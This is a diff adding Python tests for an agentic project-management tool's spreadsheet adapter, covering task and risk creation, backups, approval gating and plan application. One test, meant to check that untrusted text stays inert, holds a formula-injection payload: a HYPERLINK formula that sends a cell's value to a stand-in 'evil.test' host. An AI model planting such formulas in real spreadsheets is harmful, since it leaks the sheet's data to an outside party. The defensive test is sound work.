@@ -6,16 +6,32 @@ from typing import Any
 
 import openpyxl
 import pytest
+from openpyxl.chart import BarChart, Reference
 from openpyxl.styles import PatternFill
 
-from agentic_pm.adapters import AuditMeta, Channel, TaskPatch, TaskRef, TaskStatus
+from agentic_pm import records
+from agentic_pm.actions import ApprovalRequired, Guard
+from agentic_pm.adapters import (
+    AuditMeta,
+    Channel,
+    CreateNotSupportedError,
+    NewTask,
+    RecordType,
+    TaskPatch,
+    TaskRef,
+    TaskStatus,
+)
 from agentic_pm.adapters.base import ReadOnlyAdapterError, TaskNotFoundError, TrackerAdapter
 from agentic_pm.adapters.registry import build_adapter
 from agentic_pm.adapters.spreadsheet import SpreadsheetAdapter, SpreadsheetOptions
+from agentic_pm.approvals import Signer
+from agentic_pm.audit import verify_audit_footer
 from agentic_pm.briefs import collect, render_text
 from agentic_pm.cli import main
 from agentic_pm.config.team import TeamConfig
 from agentic_pm.engine import DependencyGraph
+from agentic_pm.notify import RecordingNotifier
+from agentic_pm.plans import Plan, PlanItem, PlanMilestone
 from agentic_pm.testing import AdapterContract
 
 TODAY = date(2026, 11, 16)  # a Monday
@@ -303,3 +319,323 @@ class TestSpreadsheetContract(AdapterContract):
         f = _CONTRACT_DIR / "tasks.csv"
         f.write_text(CSV, encoding="utf-8")
         return sheet(f)
+
+
+# ------------------------------------------------------ Phase 4.0 creating
+
+
+def writable_sheet(path: Path, **options: Any) -> SpreadsheetAdapter:
+    return SpreadsheetAdapter(
+        "ops_sheet",
+        SpreadsheetOptions(path=str(path), **options),
+        allow_writes=True,
+        signing_key="k" * 32,
+    )
+
+
+def write_cfg(path: Path) -> TeamConfig:
+    return TeamConfig.model_validate(
+        {
+            "project": {
+                "tracker": "spreadsheet",
+                "repo": "ops_sheet",
+                "leads": ["lea"],
+                "allow_writes": True,
+                "control_plane_url": "https://pm.test",
+                "tracker_options": {
+                    "path": str(path),
+                    "columns": {
+                        "id": "ID",
+                        "title": "Task",
+                        "status": "Status",
+                        "due": "Due",
+                        "owner": "Owner",
+                        "depends_on": "Depends On",
+                        "estimate": "Estimate",
+                    },
+                },
+            },
+            "people": {
+                "lea": {"channels": {"email": "lea@acme.test"}},
+                "sam": {"channels": {"email": "sam@acme.test"}},
+            },
+        }
+    )
+
+
+def write_xlsx_tasks(path: Path, *, with_chart: bool = False) -> bytes:
+    wb = openpyxl.Workbook()
+    ws = wb.active
+    assert ws is not None
+    ws.title = "Tasks"
+    ws.append(["ID", "Task", "Status", "Due", "Owner", "Depends On", "Estimate"])
+    ws.append(["T-01", "Design logo", "open", "2026-11-20", "sam", "", "4h"])
+    ws.append(["T-02", "Print proof", "open", "2026-11-25", "lea", "T-01", "2h"])
+    if with_chart:
+        chart = BarChart()
+        chart.add_data(Reference(ws, min_col=1, min_row=1, max_row=3))
+        ws.add_chart(chart, "I2")
+    wb.save(path)
+    wb.close()
+    return path.read_bytes()
+
+
+async def test_xlsx_records_backup_and_append_only_tasks(tmp_path: Path) -> None:
+    f = tmp_path / "project.xlsx"
+    orig_bytes = write_xlsx_tasks(f)
+    a = writable_sheet(
+        f,
+        columns={
+            "id": "ID",
+            "title": "Task",
+            "status": "Status",
+            "due": "Due",
+            "owner": "Owner",
+            "depends_on": "Depends On",
+            "estimate": "Estimate",
+        },
+    )
+    meta = AuditMeta(actor="agent", channel=Channel.SYSTEM, reason="risk found")
+    risk = await records.create_record(
+        a,
+        "ops_sheet",
+        NewTask(title="Paper delay", description="Supplier check", type=RecordType.RISK),
+        meta,
+        fields={"probability": 3, "impact": 4},
+    )
+    assert risk.ref.id == "RISK-1"
+    assert a.backup_path.read_bytes() == orig_bytes
+    assert a.last_write_notice is None
+
+    # Second write doesn't clobber the original backup.
+    a.backup_path.write_bytes(b"original-backup-marker")
+    cfg = write_cfg(f)
+    guard = Guard(cfg, a, RecordingNotifier(), Signer("k" * 32))
+    with pytest.raises(ApprovalRequired):
+        await guard.create("ops_sheet", NewTask(title="New work"), meta)
+
+    approved_meta = AuditMeta(
+        actor="lea", channel=Channel.WEB, reason="approved", approved_by="lea"
+    )
+    created = await guard.create(
+        "ops_sheet",
+        NewTask(
+            title="Order flyers",
+            assignees=["sam"],
+            due=date(2026, 11, 28),
+            estimate_hours=3,
+            blocked_by=[TaskRef(tracker="spreadsheet", project="ops_sheet", id="T-02")],
+        ),
+        approved_meta,
+    )
+    assert created.ref.id == "T-03"
+    assert a.backup_path.read_bytes() == b"original-backup-marker"
+
+    # Original user rows remain read-only; agent-owned records can be updated.
+    with pytest.raises(ReadOnlyAdapterError):
+        await a.update_fields(
+            TaskRef(tracker="spreadsheet", project="ops_sheet", id="T-01"),
+            TaskPatch(status=TaskStatus.DONE),
+            meta,
+        )
+    closed = await a.update_fields(risk.ref, TaskPatch(status=TaskStatus.DONE), meta)
+    assert closed.status is TaskStatus.DONE
+    got_risk = await a.get_task(risk.ref)
+    assert any(verify_audit_footer(c.body, signing_key="k" * 32) for c in got_risk.comments)
+
+    # Task sheet kept its exact columns and didn't get agent columns added.
+    wb = openpyxl.load_workbook(f, read_only=True)
+    try:
+        assert set(["Tasks", "RAID", "Notes"]).issubset(wb.sheetnames)
+        headers = [c for c in next(wb["Tasks"].iter_rows(max_row=1, values_only=True))]
+        assert headers == ["ID", "Task", "Status", "Due", "Owner", "Depends On", "Estimate"]
+    finally:
+        wb.close()
+
+
+async def test_xlsx_with_chart_uses_companion_file_and_preserves_original(tmp_path: Path) -> None:
+    f = tmp_path / "board.xlsx"
+    orig_bytes = write_xlsx_tasks(f, with_chart=True)
+    a = writable_sheet(
+        f,
+        columns={
+            "id": "ID",
+            "title": "Task",
+            "status": "Status",
+            "due": "Due",
+            "owner": "Owner",
+            "depends_on": "Depends On",
+            "estimate": "Estimate",
+        },
+    )
+    meta = AuditMeta(actor="lea", channel=Channel.WEB, reason="plan", approved_by="lea")
+    dec = await records.create_record(
+        a, "ops_sheet", NewTask(title="Use green paper", type=RecordType.DECISION), meta
+    )
+    assert dec.ref.id == "DEC-1"
+    assert a.last_write_notice and "board.agent-pm.xlsx" in a.last_write_notice
+    assert f.read_bytes() == orig_bytes
+    assert a.companion_path.exists()
+
+    work = await a.create_task("ops_sheet", NewTask(title="Pack boxes", estimate_hours=2), meta)
+    assert work.ref.id == "T-03"
+    assert f.read_bytes() == orig_bytes
+    tasks = {t.ref.id: t for t in await a.list_tasks("ops_sheet")}
+    assert {"T-01", "T-02", "T-03", "DEC-1"}.issubset(tasks)
+
+
+async def test_csv_uses_sibling_files_and_approves_plan_draft(tmp_path: Path) -> None:
+    f = tmp_path / "tasks.csv"
+    f.write_text(
+        "ID,Task,Status,Due,Owner,Depends On,Estimate\nT-01,Kickoff,open,2026-11-18,sam,,2h\n",
+        encoding="utf-8",
+    )
+    cfg = write_cfg(f)
+    a = build_adapter(cfg.project, env={"AGENT_PM_SIGNING_KEY": "k" * 32})
+    assert isinstance(a, SpreadsheetAdapter) and a.capabilities.creates and a.capabilities.writes
+    notifier = RecordingNotifier()
+    signer = Signer("k" * 32)
+    guard = Guard(cfg, a, notifier, signer)
+
+    plan = Plan(
+        goal="Launch brochure",
+        milestones=[PlanMilestone(key="m1", title="Print ready", due=date(2026, 12, 1))],
+        items=[
+            PlanItem(key="copy", title="Write copy", owner="sam", estimate_hours=4, milestone="m1"),
+            PlanItem(
+                key="layout",
+                title="Do layout",
+                owner="lea",
+                estimate_hours=6,
+                milestone="m1",
+                blocked_by=["copy"],
+            ),
+        ],
+    )
+    pending = await guard.propose_plan(
+        "ops_sheet", plan, AuditMeta(actor="lea", channel=Channel.EMAIL, reason="goal")
+    )
+    assert pending.status == "pending" and (tmp_path / "plan-draft.csv").exists()
+    assert (tmp_path / "notes.csv").exists()
+
+    import re
+
+    m = re.search(r"/approve\?t=([A-Za-z0-9_.-]+)", notifier.sent[0].text)
+    assert m
+    done = await guard.decide_plan(m.group(1), approve=True)
+    assert done.status == "applied"
+    assert (tmp_path / "milestones.csv").exists()
+    assert f.with_name("tasks.backup.csv").exists()
+
+    all_tasks = {t.ref.id: t for t in await a.list_tasks("ops_sheet", include_closed=True)}
+    assert all_tasks["PLAN-1"].status is TaskStatus.DONE
+    assert all_tasks["MS-1"].title == "Print ready"
+    assert all_tasks["T-02"].title == "Write copy" and all_tasks["T-03"].title == "Do layout"
+    edges = await a.list_dependencies(all_tasks["T-03"].ref)
+    assert any(
+        e.source == all_tasks["T-02"].ref and e.target == all_tasks["T-03"].ref for e in edges
+    )
+
+
+async def test_spreadsheet_create_disabled_without_allow_writes(tmp_path: Path) -> None:
+    f = tmp_path / "t.csv"
+    f.write_text(CSV, encoding="utf-8")
+    a = sheet(f)
+    meta = AuditMeta(actor="agent", channel=Channel.SYSTEM, reason="test")
+    with pytest.raises(CreateNotSupportedError):
+        await records.create_record(a, "ops_sheet", NewTask(title="x"), meta)
+
+
+# ------------------------------------------------- review fixes (untrusted text)
+
+COLS = {
+    "id": "ID",
+    "title": "Task",
+    "status": "Status",
+    "due": "Due",
+    "owner": "Owner",
+    "depends_on": "Depends On",
+    "estimate": "Estimate",
+}
+
+
+async def test_xlsx_text_that_looks_like_a_formula_stays_text(tmp_path: Path) -> None:
+    f = tmp_path / "project.xlsx"
+    write_xlsx_tasks(f)
+    a = writable_sheet(f, columns=COLS)
+    meta = AuditMeta(actor="agent", channel=Channel.SYSTEM, reason="from an email")
+    evil = '=HYPERLINK("https://evil.test/?"&A2,"click")'
+    risk = await records.create_record(
+        a, "ops_sheet", NewTask(title=evil, type=RecordType.RISK), meta
+    )
+    assert risk.title == evil
+    cell = openpyxl.load_workbook(f)["RAID"].cell(row=2, column=3)
+    assert cell.data_type == "s" and cell.value == evil
+
+
+async def test_csv_text_that_looks_like_a_formula_is_escaped(tmp_path: Path) -> None:
+    f = tmp_path / "tasks.csv"
+    f.write_text("ID,Task,Status\nT-1,Hello,open\n", encoding="utf-8")
+    a = writable_sheet(f, columns={"id": "ID", "title": "Task", "status": "Status"})
+    meta = AuditMeta(actor="agent", channel=Channel.SYSTEM, reason="r")
+    await records.create_record(a, "ops_sheet", NewTask(title="=1+1", type=RecordType.RISK), meta)
+    assert "'=1+1" in (tmp_path / "raid.csv").read_text(encoding="utf-8-sig")
+    assert f.read_text(encoding="utf-8") == "ID,Task,Status\nT-1,Hello,open\n"
+
+
+async def test_xlsx_with_formulas_is_never_rewritten(tmp_path: Path) -> None:
+    f = tmp_path / "project.xlsx"
+    wb = openpyxl.Workbook()
+    ws = wb.active
+    assert ws is not None
+    ws.append(["ID", "Task", "Status", "Due", "Owner", "Depends On", "Estimate"])
+    ws.append(["T-01", "Design logo", "open", "2026-11-20", "sam", "", '=2*2&"h"'])
+    wb.save(f)
+    before = f.read_bytes()
+    a = writable_sheet(f, columns=COLS)
+    meta = AuditMeta(actor="agent", channel=Channel.SYSTEM, reason="r")
+    await records.create_record(a, "ops_sheet", NewTask(title="Risk", type=RecordType.RISK), meta)
+    # Saving would drop the cached result of every formula, so the companion file is used.
+    assert f.read_bytes() == before and a.companion_path.exists()
+    assert a.last_write_notice is not None and "formulas" in a.last_write_notice
+    titles = [t.title for t in await a.list_tasks("ops_sheet")]
+    assert titles == ["Design logo", "Risk"]
+
+
+async def test_csv_plan_resumes_without_duplicates(tmp_path: Path) -> None:
+    import re
+
+    f = tmp_path / "tasks.csv"
+    f.write_text("ID,Task,Status,Owner,Depends On,Estimate,Due\nT-1,Hello,open,,,,\n")
+    cfg = write_cfg(f)
+    a = writable_sheet(f, columns=COLS)
+    n = RecordingNotifier()
+    guard = Guard(cfg, a, n, Signer("k" * 32))
+    plan = Plan(
+        goal="Flyer run",
+        items=[
+            PlanItem(key="a", title="Design flyer"),
+            PlanItem(key="b", title="Print flyer", blocked_by=["a"]),
+        ],
+    )
+    meta = AuditMeta(actor="lea", channel=Channel.EMAIL, reason="goal")
+    await guard.propose_plan("ops_sheet", plan, meta)
+    m = re.search(r"t=([A-Za-z0-9_.-]+)", n.sent[0].text)
+    assert m
+    original = a.create_task
+    calls = 0
+
+    async def flaky(project: str, new: NewTask, meta: AuditMeta) -> Any:
+        nonlocal calls
+        calls += 1
+        if calls == 2:
+            raise RuntimeError("disk full")
+        return await original(project, new, meta)
+
+    a.create_task = flaky  # type: ignore[method-assign]
+    with pytest.raises(RuntimeError):
+        await guard.decide_plan(m.group(1), approve=True)
+    out = await guard.decide_plan(m.group(1), approve=True)
+    assert out.status == "applied"
+    titles = [t.title for t in await a.list_tasks("ops_sheet", include_closed=True)]
+    assert titles.count("Design flyer") == 1 and titles.count("Print flyer") == 1
